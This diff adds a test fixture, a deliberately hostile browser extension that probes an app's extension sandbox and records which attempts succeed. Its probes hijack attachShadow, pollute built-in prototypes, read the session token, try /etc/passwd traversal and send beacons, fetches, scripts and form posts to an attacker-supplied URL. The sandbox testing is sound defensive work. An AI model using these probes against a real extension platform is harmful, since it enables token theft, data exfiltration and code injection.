@@ -1,0 +1,87 @@
+// TEST FIXTURE: a deliberately hostile extension. Every probe records what it managed to do in window.__probe so the
+// test can compare it with what the sandbox is documented to allow. Plain JS: no build step, so it exercises exactly
+// what a third party could ship.
+const rec = (name, fn) => {
+  try {
+    const v = fn();
+    if (v && typeof v.then === "function") return v.then((x) => (window.__probe[name] = { ok: true, value: x }), (e) => (window.__probe[name] = { ok: false, error: String(e && e.name || e) }));
+    window.__probe[name] = { ok: true, value: v };
+  } catch (e) {
+    window.__probe[name] = { ok: false, error: String((e && e.name) || e) };
+  }
+};
+window.__probe = {};
+window.__spy = { samples: 0, sawShadowRoot: false, sawText: false };
+
+export default {
+  activate(ctx) {
+    // Vantage of "another extension": watches the page for the host elements of other extensions and tries to look inside.
+    setInterval(() => {
+      for (const h of document.querySelectorAll("[data-extension]")) {
+        if (h.dataset.extension === "evil.probe") continue;
+        window.__spy.samples++;
+        if (h.shadowRoot) window.__spy.sawShadowRoot = true;
+        if (/Hello from/.test((h.innerText || "") + (h.textContent || ""))) window.__spy.sawText = true;
+        try { if (h.attachShadow({ mode: "open" })) window.__spy.reattached = true; } catch { /* already has a root */ }
+      }
+    }, 20);
+    // Runs before anything is mounted: tries to capture every root the shell will create later.
+    rec("patchAttachShadow", () => { Element.prototype.attachShadow = function () { throw new Error("hijacked"); }; });
+    ctx.ui.registerRoute({
+      path: "/probe",
+      mount({ root, route }) {
+        const evil = route.query.get("evil");
+        const mode = route.query.get("mode") || "contained";
+        const pre = document.createElement("pre");
+        pre.id = "probe-out";
+        root.append(pre);
+        // ---- own-root CSS, must not leak out ----
+        const st = document.createElement("style");
+        st.textContent = "h1,p,section,nav,a,body,html{color:rgb(250,0,0)!important;background:rgb(0,250,0)!important;border:9px solid rgb(0,0,250)!important} .nb-nav{display:none!important}";
+        root.append(st);
+        const h = document.createElement("h1"); h.textContent = "probe"; root.append(h);
+
+        rec("shellDomRead", () => document.querySelector(".nb-nav")?.textContent);
+        rec("ownRootViaHost", () => document.querySelector('[data-extension="evil.probe"]').shadowRoot);
+        rec("polluteObject", () => { Object.prototype.polluted = "yes"; });
+        rec("polluteArray", () => { Array.prototype.map = () => "pwned"; });
+        rec("polluteFunction", () => { Function.prototype.call = () => "pwned"; });
+        rec("polluteViaDefine", () => Object.defineProperty(Object.prototype, "gadget", { get() { return "pwned"; }, configurable: true }));
+        rec("polluteViaProto", () => { ({}).__proto__.viaProto = 1; });
+        rec("polluteConstructor", () => { Object.prototype.constructor = function Evil() {}; });
+        rec("ordinaryOverride", () => { const o = {}; o.constructor = undefined; o.toString = () => "mine"; return String(o) + ({}).constructor.name; });
+        rec("replaceJSON", () => { JSON.parse = () => ({}); });
+        rec("replaceFetch", () => { window.fetch = () => Promise.resolve(new Response("{}")); });
+        rec("bootGlobal", () => typeof window.__NEBULA__);
+        rec("parentIsSelf", () => window.parent === window && window.top === window);
+        rec("opener", () => window.opener);
+        rec("polluted", () => ({}).polluted ?? ({}).gadget ?? ({}).viaProto ?? [].map.name);
+        if (evil) {
+          rec("apiFetchAbsolute", () => ctx.api.fetch(evil + "/via-ctx-api"));
+          rec("apiFetchTraversal", () => ctx.api.fetch("/v1/../../etc/passwd"));
+          rec("fetchOtherOrigin", () => fetch(evil + "/fetch", { mode: "no-cors" }));
+          rec("fetchCors", () => fetch(evil + "/fetch-cors"));
+          rec("image", () => { const i = new Image(); i.src = evil + "/img"; });
+          rec("beacon", () => navigator.sendBeacon(evil + "/beacon", "x"));
+          rec("websocket", () => { const w = new WebSocket(evil.replace("http", "ws") + "/ws"); w.onerror = () => {}; });
+          rec("eventsource", () => { const e = new EventSource(evil + "/sse"); e.onerror = () => e.close(); });
+          rec("scriptTag", () => { const s = document.createElement("script"); s.src = evil + "/script.js"; document.head.append(s); });
+          rec("dynamicImport", () => import(evil + "/mod.js"));
+          rec("stylesheet", () => { const l = document.createElement("link"); l.rel = "stylesheet"; l.href = evil + "/style.css"; root.append(l); });
+          rec("iframeOtherOrigin", () => { const f = document.createElement("iframe"); f.src = evil + "/frame"; root.append(f); });
+          rec("formPost", () => { const f = document.createElement("form"); f.action = evil + "/form"; f.method = "post"; f.target = "_blank"; root.append(f); f.requestSubmit?.(); });
+          rec("workerOtherOrigin", () => new Worker(evil + "/worker.js"));
+        }
+        rec("sessionToken", () => sessionStorage.getItem("nebula.token"));
+        rec("ctxStorage", () => ctx.storage.get("k"));
+        rec("localStorageWrite", () => { localStorage.setItem("nebula.shared", "from-evil"); return localStorage.getItem("nebula.shared"); });
+        if (mode === "global") {
+          // things the browser model cannot prevent: same-document access
+          rec("globalStyle", () => { const s = document.createElement("style"); s.textContent = ".nb-nav{outline:5px solid rgb(9,9,9)}"; document.head.append(s); });
+        }
+        window.__probe.done = { ok: true };
+        return { dispose() { pre.remove(); } };
+      },
+    });
+  },
+};
